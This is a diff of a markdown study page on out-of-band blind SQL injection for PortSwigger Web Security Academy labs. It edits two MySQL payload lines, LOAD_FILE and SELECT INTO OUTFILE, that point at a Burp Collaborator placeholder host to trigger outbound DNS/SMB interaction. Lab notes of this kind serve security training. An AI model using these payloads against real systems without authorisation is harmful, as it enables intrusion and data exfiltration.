@@ -1,4 +1,4 @@
----
+﻿---
 description: >-
   Blind SQL Injection with Out-of-Band Interaction notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: database
@@ -47,8 +47,8 @@ layout:
 
 #### MySQL — Network Files via `LOAD_FILE` / `SELECT... INTO OUTFILE`
 
-* `LOAD_FILE('\\BURP-COLLAB-SUBDOMAIN\a')` can cause an outgoing SMB/DNS query on environments that allow network access to the file server or resolve UNC paths.
-* `SELECT... INTO OUTFILE '\\BURP-COLLAB-SUBDOMAIN\a'` writes a file on a network sharing, often causing observable network interaction on the Collaborator side.
+* `LOAD_FILE('//BURP-COLLAB-SUBDOMAIN/a')` can cause an outgoing SMB/DNS query on environments that allow network access to the file server or resolve UNC paths.
+* `SELECT... INTO OUTFILE '//BURP-COLLAB-SUBDOMAIN/a'` writes a file on a network sharing, often causing observable network interaction on the Collaborator side.
 * Note: these techniques are highly dependent on configuration (DB account privileges, server options, outgoing network access).
 
 #### Notes Pratiques
